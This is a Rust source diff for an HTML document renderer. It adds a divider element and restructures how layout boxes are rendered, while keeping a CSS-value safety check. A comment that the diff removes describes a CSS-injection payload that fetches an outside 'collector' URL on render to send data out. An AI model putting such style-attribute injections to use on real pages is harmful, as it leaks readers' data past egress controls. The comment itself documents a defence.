@@ -34,8 +34,8 @@ use std::collections::{BTreeMap, HashMap, HashSet};
 use crate::canonical::JVal;
 use crate::ops::children::{Reach, children, map_children};
 use crate::wire::{
-    Action, Binding, BoxLayout, BoxRole, BoxSpec, CellFormat, CellKindErased, ChartSpec,
-    ColumnErased, DisclosureSpec, EmbedPermission, FilterSpec, FormField, FormFieldKind, FormSpec,
+    Action, Binding, BoxLayout, BoxSpec, CellFormat, CellKindErased, ChartSpec, ColumnErased,
+    DisclosureSpec, DividerSpec, EmbedPermission, FilterSpec, FormField, FormFieldKind, FormSpec,
     GridSpec, HeadingVariant, ImageAspect, ImageFit, ImageLoading, ImageVariant, MapSpec,
     MathDisplay, MediaKind, ModalSpec, ModalityKind, Node, NodeKind, Orientation, ScrollAreaSpec,
     ScrollOrientation, SelectOption, SelectSpec, SrcSetEntry, StateBehaviour, StaticRows,
@@ -52,8 +52,8 @@ use super::bindings::{
     try_scalar_bool, try_scalar_number, try_string,
 };
 use super::class_names::{
-    grid_row_interactive_class, icon_size_class, node_class_name, sanitise_class_fragment,
-    tone_var, trend_sentiment,
+    box_role_tag_and_class, grid_row_interactive_class, icon_size_class, node_class_name,
+    sanitise_class_fragment, tone_var, trend_sentiment,
 };
 use super::egress::{
     EgressClass, EgressPolicy, deny_non_local_egress, sanitize_embed_src_for_egress,
@@ -741,6 +741,7 @@ fn render_kind(ctx: &Ctx<'_>, node: &Node, semantic_attrs: &[Attr]) -> String {
             }
             el("span", &attrs, "")
         }
+        NodeKind::Divider(spec) => render_divider(ctx, spec),
         NodeKind::Callout(spec) => {
             let heading = spec
                 .heading
@@ -1758,137 +1759,135 @@ fn render_kind(ctx: &Ctx<'_>, node: &Node, semantic_attrs: &[Attr]) -> String {
     }
 }
 
-// ─── Box — the unified container ─────────────────────────────────────────────
+// ─── Box & Divider (Phase 3159 / D78) ─────────────────────────────────────────
+
+fn render_divider(ctx: &Ctx<'_>, spec: &DividerSpec) -> String {
+    let is_vertical = spec.orientation == Orientation::Vertical;
+    let Some(label) = &spec.label else {
+        if !is_vertical {
+            return void_el(
+                "hr",
+                &[("class", s("fuaran-divider fuaran-divider-horizontal"))],
+            );
+        }
+        return el(
+            "div",
+            &[
+                ("class", s("fuaran-divider fuaran-divider-vertical")),
+                ("role", s("separator")),
+                ("aria-orientation", s("vertical")),
+            ],
+            "",
+        );
+    };
+    let dir_class = if is_vertical {
+        " fuaran-divider-vertical"
+    } else {
+        ""
+    };
+    let mut attrs: Vec<Attr> = vec![
+        (
+            "class",
+            s(format!("fuaran-divider fuaran-divider-labelled{dir_class}")),
+        ),
+        ("role", s("separator")),
+    ];
+    if is_vertical {
+        attrs.push(("aria-orientation", s("vertical")));
+    }
+    el(
+        "div",
+        &attrs,
+        &text_el(
+            "span",
+            &[("class", s("fuaran-divider-label"))],
+            &render_text(ctx.sources, label),
+        ),
+    )
+}
 
 fn render_box(ctx: &Ctx<'_>, spec: &BoxSpec) -> String {
     // Phase 1473 - appended to whichever element this box becomes, on every
     // branch: the declaration is about THIS container, and a branch that
     // dropped it would honour the document on some layouts and not others.
+    let (role_tag, role_class) = box_role_tag_and_class(spec.role);
     let brk = print_break_classes(spec.keep_together, spec.break_before);
-    if spec.role == BoxRole::Card {
-        let header = spec
-            .heading
-            .as_ref()
-            .map(|h| {
-                text_el(
-                    "header",
-                    &[("class", s("fuaran-card-heading"))],
-                    &render_text(ctx.sources, h),
-                )
-            })
-            .unwrap_or_default();
-        let body = el(
-            "div",
-            &[("class", s("fuaran-card-body"))],
-            &render_children(ctx, &spec.children),
-        );
-        return el(
-            "section",
-            &[("class", s(format!("fuaran-layout-card{brk}")))],
-            &format!("{header}{body}"),
-        );
-    }
-    if spec.role == BoxRole::Dashboard || matches!(spec.layout, BoxLayout::Auto) {
-        return el(
-            "div",
-            &[("class", s(format!("fuaran-layout-dashboard{brk}")))],
-            &render_children(ctx, &spec.children),
-        );
-    }
-    if spec.role == BoxRole::Separator {
-        return void_el(
-            "hr",
-            &[("class", s(format!("fuaran-layout-separator{brk}")))],
-        );
-    }
-    if let BoxLayout::Grid {
-        cols,
-        gap,
-        template_columns,
-    } = &spec.layout
-    {
-        let declared_template = template_columns
-            .clone()
-            .unwrap_or_else(|| format!("repeat({cols}, 1fr)"));
-        // `templateColumns` is a free string on the wire that lands verbatim in
-        // a `style` attribute — the one slot in this renderer where a decoded
-        // document writes CSS. Unsanitised, a value carrying
-        // `;background:url(https://collector/?d=…)` closed the declaration,
-        // opened a second one, and fetched on RENDER with no user act, outside
-        // the egress policy that governs every href and src in the same
-        // document, while the React client dropped the identical value silently.
-        // The rule is the shared emission grammar, so every host now emits the
-        // same bytes for the same tree, and a refusal is MARKED on the element
-        // rather than being silent.
-        let template_ok = is_safe_css_value(&declared_template);
-        let template = if template_ok {
-            declared_template
-        } else {
-            String::new()
-        };
-        let grid_style = match gap {
-            Some(gap) => format!("grid-template-columns:{template};gap:{gap}px"),
-            None => format!("grid-template-columns:{template}"),
-        };
-        let mut grid_attrs: Vec<Attr> = vec![
-            ("class", s(format!("fuaran-layout-grid{brk}"))),
-            ("style", s(grid_style)),
-        ];
-        if !template_ok {
-            grid_attrs.push((CSS_REFUSAL_ATTRIBUTE, s("grid-template-columns")));
+    let mut extra_attrs: Vec<Attr> = Vec::new();
+    let (layout_class, inline_style): (String, Option<String>) = match &spec.layout {
+        BoxLayout::Auto => ("fuaran-layout-dashboard".to_string(), None),
+        BoxLayout::Grid {
+            cols,
+            gap,
+            template_columns,
+        } => {
+            let declared_template = template_columns
+                .clone()
+                .unwrap_or_else(|| format!("repeat({cols}, 1fr)"));
+            let template_ok = is_safe_css_value(&declared_template);
+            let template = if template_ok {
+                declared_template
+            } else {
+                String::new()
+            };
+            let style = match gap {
+                Some(gap) => format!("grid-template-columns:{template};gap:{gap}px"),
+                None => format!("grid-template-columns:{template}"),
+            };
+            if !template_ok {
+                extra_attrs.push((CSS_REFUSAL_ATTRIBUTE, s("grid-template-columns")));
+            }
+            ("fuaran-layout-grid".to_string(), Some(style))
         }
-        return el("div", &grid_attrs, &render_children(ctx, &spec.children));
-    }
-    if let BoxLayout::Masonry { cols, gap } = &spec.layout {
-        // WIRE_FORMAT §3.6.7 — column-fill, realised with the CSS multi-column
-        // family. `grid-template-rows: masonry` is NOT the mechanism and must
-        // not be substituted: it is not deterministically supported across
-        // engines, so a document rendered through it would lay out as a masonry
-        // on some readers' browsers and as an ordinary grid on others'.
-        let masonry_style = match gap {
-            Some(gap) => format!("column-count:{cols};gap:{gap}px"),
-            None => format!("column-count:{cols}"),
-        };
-        return el(
-            "div",
-            &[
-                ("class", s(format!("fuaran-layout-masonry{brk}"))),
-                ("style", s(masonry_style)),
-            ],
-            &render_children(ctx, &spec.children),
-        );
-    }
-    let (dir, wrap, gap) = match &spec.layout {
+        BoxLayout::Masonry { cols, gap } => {
+            // WIRE_FORMAT §3.6.7 — column-fill, realised with the CSS multi-column
+            // family. `grid-template-rows: masonry` is NOT the mechanism.
+            let style = match gap {
+                Some(gap) => format!("column-count:{cols};gap:{gap}px"),
+                None => format!("column-count:{cols}"),
+            };
+            ("fuaran-layout-masonry".to_string(), Some(style))
+        }
         BoxLayout::Flex {
             direction,
             gap,
             wrap,
-        } => (
-            if *direction == Orientation::Horizontal {
+        } => {
+            let dir = if *direction == Orientation::Horizontal {
                 "fuaran-stack-horizontal"
             } else {
                 "fuaran-stack-vertical"
-            },
-            if *wrap { " fuaran-stack-wrap" } else { "" },
-            *gap,
-        ),
-        BoxLayout::Grid { .. } | BoxLayout::Masonry { .. } | BoxLayout::Auto => {
-            ("fuaran-stack-vertical", "", None)
+            };
+            let wrap_cls = if *wrap { " fuaran-stack-wrap" } else { "" };
+            let style = gap.map(|g| format!("gap:{g}px"));
+            (format!("fuaran-layout-stack {dir}{wrap_cls}"), style)
         }
     };
-    let class = format!("fuaran-layout-stack {dir}{wrap}{brk}");
-    match gap {
-        Some(gap) => el(
-            "div",
-            &[("class", s(class)), ("style", s(format!("gap:{gap}px")))],
-            &render_children(ctx, &spec.children),
-        ),
-        None => el(
-            "div",
-            &[("class", s(class))],
-            &render_children(ctx, &spec.children),
-        ),
+    let children_html = render_children(ctx, &spec.children);
+    if let Some(heading) = &spec.heading {
+        let header = text_el(
+            "header",
+            &[("class", s("fuaran-card-heading"))],
+            &render_text(ctx.sources, heading),
+        );
+        let mut body_attrs: Vec<Attr> =
+            vec![("class", s(format!("fuaran-card-body {layout_class}")))];
+        if let Some(style) = inline_style {
+            body_attrs.push(("style", s(style)));
+        }
+        body_attrs.extend(extra_attrs);
+        let body = el("div", &body_attrs, &children_html);
+        return el(
+            role_tag,
+            &[("class", s(format!("{role_class}{brk}")))],
+            &format!("{header}{body}"),
+        );
     }
+    let mut attrs: Vec<Attr> = vec![("class", s(format!("{role_class} {layout_class}{brk}")))];
+    if let Some(style) = inline_style {
+        attrs.push(("style", s(style)));
+    }
+    attrs.extend(extra_attrs);
+    el(role_tag, &attrs, &children_html)
 }
 
 fn render_disclosure(ctx: &Ctx<'_>, spec: &DisclosureSpec) -> String {
@@ -2020,7 +2019,6 @@ fn render_tabs(ctx: &Ctx<'_>, parent_node_id: &str, spec: &TabsSpec) -> String {
 
     let label_from_child = |child: &Node| -> String {
         if let NodeKind::Box(bs) = &child.kind
-            && bs.role == BoxRole::Card
             && let Some(heading) = &bs.heading
         {
             return render_text(ctx.sources, heading);
